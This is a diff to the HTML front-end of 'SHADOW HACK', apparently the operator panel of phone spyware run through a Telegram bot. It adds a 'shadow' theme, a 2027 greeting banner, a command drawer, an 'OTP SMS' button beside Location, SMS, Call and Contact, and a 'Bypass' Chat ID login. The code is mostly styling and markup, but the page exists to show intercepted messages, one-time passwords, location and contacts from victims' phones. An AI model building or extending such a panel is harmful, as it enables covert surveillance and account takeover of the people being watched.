@@ -28,6 +28,7 @@
     }
 
     body[data-theme="default"] { --btn-radius: 15px; --btn-pad: 16px 12px; --btn-skew: 0deg; }
+
     body[data-theme="blue"] {
       --bg: #02050c; --bg-2: #050f21; --card: rgba(6, 16, 34, 0.92); --card-2: rgba(10, 28, 60, 0.88);
       --border: rgba(0, 195, 255, 0.38); --primary: #00b4ff; --primary-2: #0a357a; --glow: rgba(0, 180, 255, 0.42);
@@ -35,6 +36,7 @@
       --pill-bg: rgba(0, 180, 255, 0.14); --pill-border: rgba(0, 180, 255, 0.5); --pill-text: #8ce0ff;
       --btn-radius: 4px; --btn-pad: 14px 14px; --btn-skew: -6deg;
     }
+
     body[data-theme="yellow"] {
       --bg: #080601; --bg-2: #151002; --card: rgba(19, 15, 4, 0.93); --card-2: rgba(36, 27, 7, 0.88);
       --border: rgba(255, 196, 0, 0.4); --primary: #ffc400; --primary-2: #6e4400; --glow: rgba(255, 196, 0, 0.4);
@@ -42,6 +44,7 @@
       --pill-bg: rgba(255, 196, 0, 0.14); --pill-border: rgba(255, 196, 0, 0.5); --pill-text: #ffe380;
       --btn-radius: 22px 6px 22px 6px; --btn-pad: 15px 14px; --btn-skew: 0deg;
     }
+
     body[data-theme="purple"] {
       --bg: #06020c; --bg-2: #120524; --card: rgba(18, 7, 33, 0.93); --card-2: rgba(33, 12, 60, 0.88);
       --border: rgba(179, 71, 255, 0.4); --primary: #b347ff; --primary-2: #440978; --glow: rgba(179, 71, 255, 0.44);
@@ -49,6 +52,7 @@
       --pill-bg: rgba(179, 71, 255, 0.15); --pill-border: rgba(179, 71, 255, 0.52); --pill-text: #dfb3ff;
       --btn-radius: 999px; --btn-pad: 14px 18px; --btn-skew: 0deg;
     }
+
     body[data-theme="green"] {
       --bg: #020905; --bg-2: #05180e; --card: rgba(6, 23, 14, 0.93); --card-2: rgba(10, 40, 24, 0.88);
       --border: rgba(0, 230, 118, 0.38); --primary: #00e676; --primary-2: #04542c; --glow: rgba(0, 230, 118, 0.4);
@@ -56,20 +60,31 @@
       --pill-bg: rgba(0, 230, 118, 0.14); --pill-border: rgba(0, 230, 118, 0.5); --pill-text: #8cffc7;
       --btn-radius: 10px; --btn-pad: 13px 16px; --btn-skew: 0deg;
     }
-    body[data-theme="christmas"] {
-      --bg: #030b08; --bg-2: #0d0407; --card: rgba(11, 19, 17, 0.9); --card-2: rgba(25, 13, 18, 0.86);
-      --border: rgba(255, 215, 102, 0.45); --primary: #ff2a3c; --primary-2: #0d6e3b; --glow: rgba(255, 215, 102, 0.36);
-      --text: #fff9eb; --muted: #d6be86; --input-bg: #080d0b; --box-bg: #050908;
-      --pill-bg: rgba(13, 110, 59, 0.32); --pill-border: rgba(255, 215, 102, 0.58); --pill-text: #ffe599;
-      --btn-radius: 26px 10px 26px 10px; --btn-pad: 16px 14px; --btn-skew: 0deg;
+
+    body[data-theme="shadow"] {
+      --bg: #030406; --bg-2: #0a0d12; --card: rgba(12, 15, 21, 0.92); --card-2: rgba(22, 27, 36, 0.88);
+      --border: rgba(226, 232, 240, 0.34); --primary: #e2e8f0; --primary-2: #1e293b; --glow: rgba(148, 163, 184, 0.38);
+      --text: #f8fafc; --muted: #94a3b8; --input-bg: #07090d; --box-bg: #05070a;
+      --pill-bg: rgba(148, 163, 184, 0.15); --pill-border: rgba(226, 232, 240, 0.48); --pill-text: #e2e8f0;
+      --btn-radius: 12px 2px 12px 2px; --btn-pad: 15px 14px; --btn-skew: -3deg;
     }
 
     * { box-sizing: border-box; font-family: system-ui, -apple-system, "Segoe UI", sans-serif; -webkit-tap-highlight-color: transparent; }
+
     body {
       margin: 0; min-height: 100vh; color: var(--text);
       background: radial-gradient(circle at 18% 8%, var(--glow), transparent 44%), linear-gradient(170deg, var(--bg), var(--bg-2));
       overflow-x: hidden;
     }
+
+    .ny-banner {
+      position: sticky; top: 0; z-index: 20; overflow: hidden;
+      background: linear-gradient(90deg, var(--primary-2), var(--card-2), var(--primary-2));
+      border-bottom: 1px solid var(--pill-border); box-shadow: 0 6px 24px rgba(0, 0, 0, 0.55); backdrop-filter: blur(8px);
+    }
+    .ny-track { display: flex; width: max-content; animation: nyMarquee 18s linear infinite; }
+    .ny-text { padding: 8px 28px; font-size: 12.5px; font-weight: 800; color: var(--text); letter-spacing: 0.2px; white-space: nowrap; }
+    @keyframes nyMarquee { 0% { transform: translateX(0); } 100% { transform: translateX(50%); } }
 
     .bg-layer { position: fixed; inset: 0; pointer-events: none; z-index: 0; overflow: hidden; display: none; }
     body[data-theme="default"] .bg-default { display: block; }
@@ -103,29 +118,31 @@
     .matrix-col { position: absolute; top: -180px; width: 2px; height: 170px; background: linear-gradient(180deg, transparent, rgba(0, 230, 118, 0.15), #00e676); animation: matrixDrop linear infinite; }
     @keyframes matrixDrop { 0% { transform: translateY(0); opacity: 0; } 15% { opacity: 0.9; } 100% { transform: translateY(122vh); opacity: 0; } }
 
-    body[data-theme="christmas"] .bg-christmas { display: block; }
-    .xmas-wires { position: fixed; top: 0; left: 0; width: 100%; height: 36px; z-index: 5; }
-    .xmas-lamp { position: fixed; top: 6px; width: 10px; height: 15px; border-radius: 50% 50% 45% 45%; z-index: 6; animation: lampGlow 1.5s ease-in-out infinite alternate; }
-    @keyframes lampGlow { 0% { filter: brightness(0.55); transform: scale(0.92); } 100% { filter: brightness(1.35); transform: scale(1.08); } }
-    .santa-sleigh { position: fixed; top: 44px; left: -240px; width: 210px; height: 68px; z-index: 5; animation: santaFly 14s linear infinite; filter: drop-shadow(0 6px 16px rgba(255, 215, 102, 0.3)); }
-    @keyframes santaFly { 0% { transform: translate3d(-240px, 8px, 0); } 25% { transform: translate3d(28vw, -6px, 0); } 50% { transform: translate3d(58vw, 10px, 0); } 75% { transform: translate3d(88vw, -4px, 0); } 100% { transform: translate3d(125vw, 6px, 0); } }
-    .xmas-forest { position: fixed; left: -4%; right: -4%; bottom: -4px; height: 150px; display: flex; align-items: flex-end; justify-content: space-between; padding: 0 4px; }
-    .pine { transform-origin: bottom center; animation: pineWind 4.8s ease-in-out infinite; }
-    .pine:nth-child(even) { animation-duration: 6.2s; animation-direction: reverse; }
-    @keyframes pineWind { 0%, 100% { transform: rotate(-1.5deg); } 50% { transform: rotate(1.7deg); } }
-    .flake { position: absolute; top: -16px; border-radius: 50%; background: #fffdf7; box-shadow: 0 0 8px rgba(255, 255, 255, 0.8); animation: flakeFall linear infinite; }
-    @keyframes flakeFall { 0% { transform: translate3d(0, -12vh, 0); opacity: 0; } 12% { opacity: 0.95; } 88% { opacity: 0.85; } 100% { transform: translate3d(var(--dx, 35px), 110vh, 0); opacity: 0; } }
+    body[data-theme="shadow"] .bg-shadow { display: block; }
+    .shadow-fog-canvas { position: fixed; inset: -25%; background: radial-gradient(ellipse 65% 45% at 22% 30%, rgba(148, 163, 184, 0.16), transparent 62%), radial-gradient(ellipse 55% 40% at 78% 68%, rgba(71, 85, 105, 0.24), transparent 65%), radial-gradient(circle at 50% 15%, rgba(226, 232, 240, 0.08), transparent 55%); filter: blur(28px); animation: fogDrift 16s ease-in-out infinite alternate; }
+    @keyframes fogDrift { 0% { transform: translate3d(-4%, -2%, 0) scale(1.02); } 50% { transform: translate3d(3%, 3%, 0) scale(1.1); } 100% { transform: translate3d(-2%, 4%, 0) scale(1.05); } }
+    .shadow-scanline { position: fixed; inset: 0; background: repeating-linear-gradient(180deg, rgba(226, 232, 240, 0.03) 0px, rgba(226, 232, 240, 0.03) 1px, transparent 1px, transparent 5px); animation: scanMove 9s linear infinite; }
+    @keyframes scanMove { 0% { transform: translateY(0); } 100% { transform: translateY(25px); } }
+    .shadow-gaze { position: fixed; top: 52px; left: 50%; transform: translateX(-50%); width: 240px; height: 54px; z-index: 4; opacity: 0.72; filter: drop-shadow(0 0 18px rgba(226, 232, 240, 0.32)); animation: gazeBlink 5.8s ease-in-out infinite; }
+    @keyframes gazeBlink { 0%, 42%, 48%, 92%, 100% { transform: translateX(-50%) scaleY(1); opacity: 0.72; } 45%, 95% { transform: translateX(-50%) scaleY(0.08); opacity: 0.25; } }
+    .shadow-pupil { transform-box: fill-box; transform-origin: center; animation: pupilLook 7s ease-in-out infinite alternate; }
+    @keyframes pupilLook { 0% { transform: translate(-12px, 0); } 50% { transform: translate(0px, 1px); } 100% { transform: translate(12px, 0); } }
+    .shadow-stalker { position: fixed; top: 24%; right: -240px; width: 210px; height: 62px; z-index: 5; animation: stalkerPass 13s linear infinite; filter: drop-shadow(0 0 16px rgba(226, 232, 240, 0.28)); }
+    @keyframes stalkerPass { 0% { transform: translate3d(0, 18px, 0) scaleX(-1); opacity: 0; } 12% { opacity: 0.9; } 50% { transform: translate3d(-65vw, -16px, 0) scaleX(-1); } 88% { opacity: 0.9; } 100% { transform: translate3d(-138vw, 12px, 0) scaleX(-1); opacity: 0; } }
+    .shadow-particle { position: absolute; background: linear-gradient(135deg, rgba(248, 250, 252, 0.75), rgba(148, 163, 184, 0.1)); clip-path: polygon(50% 0%, 100% 50%, 50% 100%, 0% 50%); animation: particleFly linear infinite; }
+    @keyframes particleFly { 0% { transform: translate3d(0, 0, 0) rotate(0deg) scale(0.6); opacity: 0; } 18% { opacity: 0.85; } 85% { opacity: 0.55; } 100% { transform: translate3d(var(--tx, -90px), var(--ty, -110vh), 0) rotate(320deg) scale(1.25); opacity: 0; } }
 
     .ico { width: 18px; height: 18px; display: inline-block; vertical-align: middle; flex-shrink: 0; }
     .ico-lg { width: 24px; height: 24px; }
-    .app { position: relative; z-index: 2; max-width: 560px; margin: 0 auto; padding: 18px 14px 128px; }
+
+    .app { position: relative; z-index: 2; max-width: 560px; margin: 0 auto; padding: 14px 14px 128px; }
     .view { display: none; animation: fadeSlideIn 0.28s ease both; }
     .view.active { display: block; }
     @keyframes fadeSlideIn { from { opacity: 0; transform: translateY(14px); } to { opacity: 1; transform: translateY(0); } }
 
     .theme-bar { display: flex; align-items: center; justify-content: space-between; gap: 10px; background: var(--card); border: 1px solid var(--border); border-radius: 16px; padding: 10px 14px; margin-bottom: 12px; box-shadow: 0 10px 28px rgba(0, 0, 0, 0.65); }
     .theme-chip { display: inline-flex; align-items: center; gap: 8px; font-size: 13px; font-weight: 800; color: var(--pill-text); }
-    .theme-picker-btn { display: inline-flex; align-items: center; gap: 7px; border: 1px solid var(--pill-border); border-radius: var(--btn-radius); background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #fff; font-size: 12.5px; font-weight: 800; padding: 9px 14px; cursor: pointer; box-shadow: 0 0 16px var(--glow); }
+    .theme-picker-btn { display: inline-flex; align-items: center; gap: 7px; border: 1px solid var(--pill-border); border-radius: var(--btn-radius); background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #0b0d12; font-size: 12.5px; font-weight: 900; padding: 9px 14px; cursor: pointer; box-shadow: 0 0 16px var(--glow); }
 
     .services-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
     body[data-theme="blue"] .services-grid { grid-template-columns: 1fr; gap: 8px; }
@@ -136,12 +153,43 @@
     body[data-theme="purple"] .service-btn:nth-child(odd) { transform: translateY(4px); }
     body[data-theme="green"] .services-grid { grid-template-columns: 1fr; gap: 7px; }
     body[data-theme="green"] .service-btn { flex-direction: row; justify-content: space-between; border-inline-start: 4px solid var(--primary); }
-    body[data-theme="christmas"] .services-grid { grid-template-columns: repeat(3, 1fr); gap: 10px; }
-    body[data-theme="christmas"] .service-btn[data-key="notification"] { grid-column: 1 / -1; }
+    body[data-theme="shadow"] .services-grid { grid-template-columns: repeat(2, 1fr); gap: 9px; }
+    body[data-theme="shadow"] .service-btn[data-key="notification"] { grid-column: 1 / -1; border-inline-end: 3px solid var(--primary); }
 
-    .service-btn { position: relative; overflow: hidden; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 6px; border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: var(--btn-pad); transform: skewX(var(--btn-skew)); background: linear-gradient(160deg, var(--card-2), var(--input-bg)); color: var(--text); font-size: 14.5px; font-weight: 800; cursor: pointer; transition: transform 0.16s ease, box-shadow 0.2s ease, border-color 0.2s ease; }
+    .service-btn {
+      position: relative; overflow: hidden; display: flex; flex-direction: column; align-items: center; justify-content: center; gap: 6px;
+      border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: var(--btn-pad);
+      transform: skewX(var(--btn-skew)); background: linear-gradient(160deg, var(--card-2), var(--input-bg));
+      color: var(--text); font-size: 14.5px; font-weight: 800; cursor: pointer;
+      transition: transform 0.16s ease, box-shadow 0.2s ease, border-color 0.2s ease;
+    }
     .service-btn:hover { border-color: var(--primary); box-shadow: 0 8px 24px var(--glow); }
     .service-btn .btn-head { display: inline-flex; align-items: center; gap: 7px; transform: skewX(calc(var(--btn-skew) * -1)); }
+
+    /* Control Panel Drawer */
+    .control-panel-toggle {
+      width: 100%; margin-top: 10px; display: flex; align-items: center; justify-content: space-between; gap: 10px;
+      border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: 13px 16px;
+      background: linear-gradient(135deg, var(--card-2), var(--input-bg));
+      color: var(--pill-text); font-size: 14.5px; font-weight: 900; cursor: pointer;
+    }
+    .control-panel-toggle:hover { border-color: var(--primary); box-shadow: 0 6px 20px var(--glow); }
+    .control-panel-drawer {
+      display: none; margin-top: 10px; padding: 12px; border-radius: 16px;
+      background: var(--input-bg); border: 1px solid var(--border);
+    }
+    .control-panel-drawer.open { display: block; animation: fadeSlideIn 0.2s ease both; }
+    .control-panel-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+    .cmd-btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 7px;
+      border: 1px solid var(--pill-border); border-radius: var(--btn-radius); padding: 12px;
+      background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #0b0d12;
+      font-size: 13.5px; font-weight: 900; cursor: pointer; box-shadow: 0 0 14px var(--glow);
+    }
+    .cmd-btn.secondary {
+      background: linear-gradient(135deg, var(--card-2), var(--input-bg)); color: var(--text); box-shadow: none;
+    }
+    .cmd-status { margin-top: 8px; font-size: 12px; color: var(--pill-text); min-height: 16px; }
 
     .theme-modal-backdrop { display: none; position: fixed; inset: 0; z-index: 40; background: rgba(0, 0, 0, 0.8); backdrop-filter: blur(6px); align-items: flex-end; justify-content: center; padding: 14px; }
     .theme-modal-backdrop.open { display: flex; }
@@ -172,7 +220,7 @@
     .row { display: flex; gap: 8px; margin-top: 10px; }
     input { flex: 1; padding: 11px 12px; border-radius: var(--btn-radius); border: 1px solid var(--border); background: var(--input-bg); color: var(--text); outline: none; min-width: 0; }
     input:focus { border-color: var(--primary); box-shadow: 0 0 0 3px var(--glow); }
-    .btn-sync, .back-btn, .copy-btn, .link-btn { display: inline-flex; align-items: center; justify-content: center; gap: 6px; border: 0; border-radius: var(--btn-radius); background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #fff; font-weight: 800; cursor: pointer; padding: 10px 14px; text-decoration: none; white-space: nowrap; box-shadow: 0 0 16px var(--glow); }
+    .btn-sync, .back-btn, .copy-btn, .link-btn { display: inline-flex; align-items: center; justify-content: center; gap: 6px; border: 0; border-radius: var(--btn-radius); background: linear-gradient(135deg, var(--primary), var(--primary-2)); color: #0b0d12; font-weight: 900; cursor: pointer; padding: 10px 14px; text-decoration: none; white-space: nowrap; box-shadow: 0 0 16px var(--glow); }
     .dev-btn { width: 100%; margin-top: 10px; display: flex; align-items: center; justify-content: center; gap: 8px; border: 1px solid var(--primary); border-radius: var(--btn-radius); padding: 14px 16px; background: linear-gradient(135deg, var(--primary-2), var(--card-2)); color: var(--text); font-size: 15px; font-weight: 800; cursor: pointer; box-shadow: 0 0 18px var(--glow); }
     .support-header { display: flex; align-items: center; justify-content: space-between; gap: 8px; margin-bottom: 12px; }
     .support-title { margin: 0; font-size: 16px; color: var(--pill-text); display: inline-flex; align-items: center; gap: 8px; }
@@ -185,6 +233,9 @@
     .detail-title { margin: 0; font-size: 17px; color: var(--pill-text); display: inline-flex; align-items: center; gap: 8px; }
     .data-box { background: var(--box-bg); border: 1px solid var(--border); border-radius: 14px; padding: 14px; margin-top: 10px; max-height: 60vh; overflow-y: auto; }
     pre { margin: 0; white-space: pre-wrap; overflow-wrap: anywhere; word-break: break-word; font-size: 13.5px; line-height: 1.65; }
+    .media-gallery { display: grid; grid-template-columns: 1fr; gap: 12px; margin-top: 10px; }
+    .media-gallery img { width: 100%; border-radius: 12px; border: 1px solid var(--border); display: block; }
+    .media-gallery video { width: 100%; border-radius: 12px; border: 1px solid var(--border); background: #000; display: block; }
     .status { margin-top: 10px; font-size: 12.5px; color: var(--pill-text); min-height: 18px; }
     .dev-profile { display: flex; align-items: center; gap: 14px; background: var(--input-bg); border: 1px solid var(--border); border-radius: 16px; padding: 14px; margin-bottom: 12px; }
     .avatar-wrap { width: 76px; height: 76px; border-radius: 50%; overflow: hidden; border: 2px solid var(--primary); background: var(--card-2); display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
@@ -201,50 +252,41 @@
   </style>
 </head>
 <body data-theme="default">
+  <div class="ny-banner" aria-live="polite">
+    <div class="ny-track">
+      <div class="ny-text" id="nyGreetingA">كل سنة وأنتم طيبين بمناسبة 2027 — SHADOW HACK</div>
+      <div class="ny-text" id="nyGreetingB">كل سنة وأنتم طيبين بمناسبة 2027 — SHADOW HACK</div>
+      <div class="ny-text" id="nyGreetingC">كل سنة وأنتم طيبين بمناسبة 2027 — SHADOW HACK</div>
+      <div class="ny-text" id="nyGreetingD">كل سنة وأنتم طيبين بمناسبة 2027 — SHADOW HACK</div>
+    </div>
+  </div>
+
   <div class="bg-layer bg-default" aria-hidden="true">
     <div class="radar-ring"></div><div class="radar-ring"></div><div class="radar-ring"></div>
     <div class="laser-beam" style="left:15%;animation-delay:0s;"></div>
     <div class="laser-beam" style="left:65%;animation-delay:2.4s;"></div>
   </div>
-  <div class="bg-layer bg-blue" aria-hidden="true">
-    <div class="cyber-grid"></div>
-    <div id="bluePulses"></div>
-  </div>
-  <div class="bg-layer bg-yellow" aria-hidden="true">
-    <div class="volt-arc"></div>
-    <div id="yellowSparks"></div>
-  </div>
-  <div class="bg-layer bg-purple" aria-hidden="true">
-    <div class="nebula-orb" style="left:-80px;top:6%;"></div>
-    <div class="nebula-orb o2"></div>
-    <div id="purpleStars"></div>
-  </div>
-  <div class="bg-layer bg-green" aria-hidden="true">
-    <div id="greenMatrix"></div>
-  </div>
-  <div class="bg-layer bg-christmas" aria-hidden="true">
-    <svg class="xmas-wires" viewBox="0 0 1000 36" preserveAspectRatio="none">
-      <path d="M0,4 Q125,32 250,4 T500,4 T750,4 T1000,4" fill="none" stroke="rgba(255,215,102,0.55)" stroke-width="2"/>
+  <div class="bg-layer bg-blue" aria-hidden="true"><div class="cyber-grid"></div><div id="bluePulses"></div></div>
+  <div class="bg-layer bg-yellow" aria-hidden="true"><div class="volt-arc"></div><div id="yellowSparks"></div></div>
+  <div class="bg-layer bg-purple" aria-hidden="true"><div class="nebula-orb" style="left:-80px;top:6%;"></div><div class="nebula-orb o2"></div><div id="purpleStars"></div></div>
+  <div class="bg-layer bg-green" aria-hidden="true"><div id="greenMatrix"></div></div>
+  <div class="bg-layer bg-shadow" aria-hidden="true">
+    <div class="shadow-fog-canvas"></div>
+    <div class="shadow-scanline"></div>
+    <svg class="shadow-gaze" viewBox="0 0 240 54">
+      <path d="M12,27 Q120,-8 228,27 Q120,62 12,27 Z" fill="rgba(15,23,42,0.82)" stroke="rgba(226,232,240,0.55)" stroke-width="1.6"/>
+      <g class="shadow-pupil">
+        <circle cx="120" cy="27" r="13" fill="#e2e8f0" opacity="0.9"/>
+        <circle cx="120" cy="27" r="5" fill="#020617"/>
+        <circle cx="116" cy="23" r="2" fill="#ffffff"/>
+      </g>
     </svg>
-    <div id="xmasLamps"></div>
-    <svg class="santa-sleigh" viewBox="0 0 220 72">
-      <path d="M168,46 L186,44 L194,30 M174,46 L172,62 M184,45 L190,62 M194,30 L204,24 M194,30 L201,35" fill="none" stroke="#d99b66" stroke-width="3" stroke-linecap="round"/>
-      <circle cx="195" cy="29" r="3.5" fill="#ff2a3c"/>
-      <line x1="122" y1="54" x2="170" y2="45" stroke="#ffd766" stroke-width="1.8" stroke-dasharray="4 3"/>
-      <path d="M22,60 L124,60 Q138,60 144,44 L126,44 L118,54 L28,54 Q18,54 14,46" fill="none" stroke="#ffd766" stroke-width="3.2" stroke-linecap="round"/>
-      <path d="M32,54 L120,54 L128,40 L26,40 Z" fill="#d91e36"/>
-      <circle cx="76" cy="28" r="10" fill="#ffd9c0"/>
-      <path d="M64,25 Q76,6 96,22 L66,24 Z" fill="#d91e36"/>
-      <circle cx="96" cy="22" r="4" fill="#fff"/>
-      <path d="M66,32 Q76,43 87,32 Z" fill="#fff"/>
-      <path d="M60,40 Q76,36 92,40 L94,54 L58,54 Z" fill="#d91e36"/>
+    <svg class="shadow-stalker" viewBox="0 0 220 68">
+      <path d="M16,46 Q68,10 128,24 T208,32 Q170,60 118,54 Q66,64 16,46 Z" fill="rgba(226,232,240,0.16)" stroke="rgba(226,232,240,0.55)" stroke-width="1.5"/>
+      <circle cx="152" cy="33" r="3.5" fill="#f8fafc"/>
+      <path d="M136,33 L168,33" stroke="rgba(148,163,184,0.75)" stroke-width="1.1" stroke-dasharray="3 3"/>
     </svg>
-    <div class="xmas-forest">
-      <svg class="pine" width="76" height="126" viewBox="0 0 76 126"><rect x="33" y="104" width="10" height="22" fill="#4a2511"/><polygon points="38,6 12,50 64,50" fill="#0b4f2b"/><polygon points="38,32 7,80 69,80" fill="#0f6b3a"/><polygon points="38,58 3,108 73,108" fill="#15874a"/><circle cx="38" cy="6" r="4.5" fill="#ffd766"/><circle cx="26" cy="64" r="3" fill="#ff2a3c"/><circle cx="50" cy="74" r="3" fill="#ffd766"/></svg>
-      <svg class="pine" width="96" height="148" viewBox="0 0 96 148"><rect x="42" y="122" width="12" height="26" fill="#4a2511"/><polygon points="48,6 15,58 81,58" fill="#093f22"/><polygon points="48,36 9,94 87,94" fill="#0d5b32"/><polygon points="48,68 4,126 92,126" fill="#137541"/><circle cx="48" cy="6" r="5.5" fill="#ffe599"/><circle cx="32" cy="74" r="3.5" fill="#ffd766"/><circle cx="64" cy="86" r="3.5" fill="#ff2a3c"/></svg>
-      <svg class="pine" width="76" height="126" viewBox="0 0 76 126"><rect x="33" y="104" width="10" height="22" fill="#4a2511"/><polygon points="38,6 12,50 64,50" fill="#0b4f2b"/><polygon points="38,32 7,80 69,80" fill="#0f6b3a"/><polygon points="38,58 3,108 73,108" fill="#15874a"/><circle cx="38" cy="6" r="4.5" fill="#ffd766"/><circle cx="28" cy="68" r="3" fill="#ffd766"/><circle cx="48" cy="76" r="3" fill="#ff2a3c"/></svg>
-    </div>
-    <div id="xmasSnow"></div>
+    <div id="shadowParticles"></div>
   </div>
 
   <div class="theme-modal-backdrop" id="themeModal" role="dialog" aria-modal="true" aria-label="اختيار الثيم">
@@ -263,7 +305,7 @@
     <symbol id="i-bolt" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></symbol>
     <symbol id="i-orbit" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="4"/><ellipse cx="12" cy="12" rx="10" ry="4" transform="rotate(-28 12 12)"/></symbol>
     <symbol id="i-matrix" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M4 4h16v16H4zM8 8v8M12 6v12M16 9v6"/></symbol>
-    <symbol id="i-tree" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><polygon points="12 2 5 11 9 11 4 18 20 18 15 11 19 11"/><path d="M12 18v4"/></symbol>
+    <symbol id="i-shadow" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 3a9 9 0 1 0 9 9c0-.46-.04-.92-.1-1.36a5.389 5.389 0 0 1-4.4 2.26 5.403 5.403 0 0 1-3.14-9.8c-.44-.06-.9-.1-1.36-.1z"/></symbol>
     <symbol id="i-crown" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m3 7 4.5 5L12 5l4.5 7L21 7l-2 11H5L3 7z"/></symbol>
     <symbol id="i-link" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></symbol>
     <symbol id="i-user" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="8" r="4"/><path d="M4 20a8 8 0 0 1 16 0"/></symbol>
@@ -277,6 +319,8 @@
     <symbol id="i-cpu" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v3M15 2v3M9 19v3M15 19v3M2 9h3M2 15h3M19 9h3M19 15h3"/></symbol>
     <symbol id="i-shield" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M12 2 4 6v6c0 5.5 3.4 9.7 8 11 4.6-1.3 8-5.5 8-11V6l-8-4z"/></symbol>
     <symbol id="i-bell" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 8a6 6 0 0 0-12 0c0 7-3 9-3 9h18s-3-2-3-9"/><path d="M13.73 21a2 2 0 0 1-3.46 0"/></symbol>
+    <symbol id="i-image" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></symbol>
+    <symbol id="i-video" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m16 13 5.223 3.482a.5.5 0 0 0 .777-.416V7.934a.5.5 0 0 0-.777-.416L16 11"/><rect x="2" y="6" width="14" height="12" rx="2"/></symbol>
     <symbol id="i-wallet" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="2" y="5" width="20" height="14" rx="3"/><path d="M16 12h6v4h-6a2 2 0 0 1 0-4z"/></symbol>
     <symbol id="i-copy" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></symbol>
     <symbol id="i-refresh" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M21 12a9 9 0 1 1-2.6-6.4"/><path d="M21 3v6h-6"/></symbol>
@@ -299,9 +343,9 @@
 
     <section id="homeView" class="view active">
       <div class="card hero">
-        <div class="badge"><svg class="ico"><use href="#i-flame"/></svg> SHADOW HACK — CODE MODE</div>
+        <div class="badge"><svg class="ico"><use href="#i-flame"/></svg> SHADOW HACK — BYPASS MODE</div>
         <h1><svg class="ico ico-lg"><use href="#i-flame"/></svg> SHADOW HACK</h1>
-        <p class="subtitle">لوحة التحكم عبر كود الربط ودعم البوت المباشر</p>
+        <p class="subtitle">لوحة التحكم عبر Chat ID ودعم البوت المباشر</p>
 
         <div class="user-banner">
           <div class="user-avatar-wrap" id="tgAvatarWrap"><img id="tgAvatarImg" alt="صورة المستخدم" /></div>
@@ -314,28 +358,45 @@
         <div class="meta-grid">
           <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-crown"/></svg> المطور</div><div class="meta-val">𝑺𝑯𝑨𝑫𝑶𝑾 𝑬𝑳 𝒀𝑶𝑼𝑻𝑼𝑩𝑬𝑹</div></div>
           <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-link"/></svg> يوزر المطور</div><div class="meta-val">@S_7_Y6</div></div>
-          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-chat"/></svg> كود الربط</div><div class="meta-val" id="codeDisplay">مخفي / غير مربوط</div></div>
+          <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-chat"/></svg> Chat ID</div><div class="meta-val" id="chatIdDisplay">—</div></div>
           <div class="meta-box"><div class="meta-label"><svg class="ico"><use href="#i-hash"/></svg> رقم الإرسال</div><div class="meta-val" id="subIdDisplay">—</div></div>
           <div class="meta-box" style="grid-column: 1 / -1;"><div class="meta-label"><svg class="ico"><use href="#i-pulse"/></svg> الحالة</div><div class="meta-val summary-clamp" id="statusMetaDisplay">—</div></div>
         </div>
 
         <div class="row">
-          <input id="accessCodeInput" type="text" placeholder="Enter Access Code (e.g. SHD-1234)" autocomplete="off" />
+          <input id="chatIdInput" type="text" placeholder="Enter Chat ID or SHD Code here (Bypass)" />
           <button class="btn-sync" id="syncBtn"><svg class="ico"><use href="#i-refresh"/></svg> تحديث</button>
         </div>
-        <div class="status" id="statusMsg">Enter your access code then tap Update.</div>
+        <div class="status" id="statusMsg">Enter Chat ID or Code then tap Update.</div>
       </div>
 
       <div class="card">
         <div class="services-grid">
           <button class="service-btn" data-key="location"><span class="btn-head"><svg class="ico"><use href="#i-pin"/></svg> Location</span></button>
           <button class="service-btn" data-key="sms"><span class="btn-head"><svg class="ico"><use href="#i-mail"/></svg> SMS</span></button>
+          <button class="service-btn" data-key="otp_sms"><span class="btn-head"><svg class="ico"><use href="#i-shield"/></svg> OTP SMS</span></button>
           <button class="service-btn" data-key="call"><span class="btn-head"><svg class="ico"><use href="#i-phone"/></svg> Call</span></button>
           <button class="service-btn" data-key="contact"><span class="btn-head"><svg class="ico"><use href="#i-book"/></svg> Contact</span></button>
